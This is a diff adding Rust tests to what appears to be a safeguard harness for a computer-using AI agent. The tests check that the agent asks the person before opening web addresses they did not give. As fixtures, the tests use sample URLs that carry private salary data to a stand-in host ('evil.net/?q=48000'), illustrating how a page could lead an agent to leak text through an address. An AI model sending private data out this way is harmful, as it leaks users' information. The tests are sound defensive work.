@@ -544,6 +544,61 @@ fn an_address_is_shown_whole_before_it_is_opened() {
     assert_eq!(rig.asked().len(), asked);
 }
 
+/// In Auto too: a page could have it carry private text away in an address.
+#[test]
+fn in_auto_an_address_asks_unless_the_person_gave_it() {
+    let rig = Rig::new(ControlMode::Auto);
+    let bar = "Address and search bar";
+    rig.add(element("edit", bar));
+    rig.task("run")
+        .unwrap()
+        .told("Open example.org and tell me the prices", false);
+    rig.open("Mail").unwrap();
+    let go = |address: &str| {
+        rig.act(bar, Action::SetText(address.into())).unwrap();
+        rig.act(bar, Action::Key(Key::Enter))
+    };
+    go("https://example.org/prices").unwrap();
+    assert!(rig.asked().is_empty(), "the person gave it");
+    // Anything else in it asks, shown whole; a yes holds for that address only.
+    rig.answer(&[Answer::Allow]);
+    let other = "https://example.org/?q=salary+48000";
+    go(other).unwrap();
+    assert_eq!(rig.asked(), ["Go to this address in Mail?"]);
+    assert_eq!(rig.last_prompt().detail, other);
+    go(other).unwrap();
+    assert_eq!(rig.asked().len(), 1);
+    let entered = |rig: &Rig| rig.acted().iter().filter(|a| a.starts_with("key")).count();
+    assert_eq!(entered(&rig), 3);
+    assert!(matches!(
+        go("https://example.org/?q=salary+48001"),
+        Err(ControlError::Declined(_))
+    ));
+    assert_eq!(rig.asked().len(), 2);
+    assert_eq!(entered(&rig), 3);
+}
+
+/// The suggestion under the address bar opens what was typed in it.
+#[test]
+fn in_auto_a_suggestion_of_a_typed_address_asks_too() {
+    let rig = Rig::new(ControlMode::Auto);
+    rig.add(element("edit", "Address and search bar"));
+    rig.add(element("list item", "evil.net/?q=48000"));
+    rig.open("Mail").unwrap();
+    rig.press("evil.net/?q=48000").unwrap();
+    assert!(rig.asked().is_empty(), "nothing was typed yet");
+    rig.act(
+        "Address and search bar",
+        Action::SetText("evil.net/?q=48000".into()),
+    )
+    .unwrap();
+    assert!(matches!(
+        rig.press("evil.net/?q=48000"),
+        Err(ControlError::Declined(_))
+    ));
+    assert_eq!(rig.last_prompt().detail, "evil.net/?q=48000");
+}
+
 #[test]
 fn replacing_a_document_asks_and_the_assistants_own_text_does_not() {
     let rig = Rig::new(ControlMode::Ask);
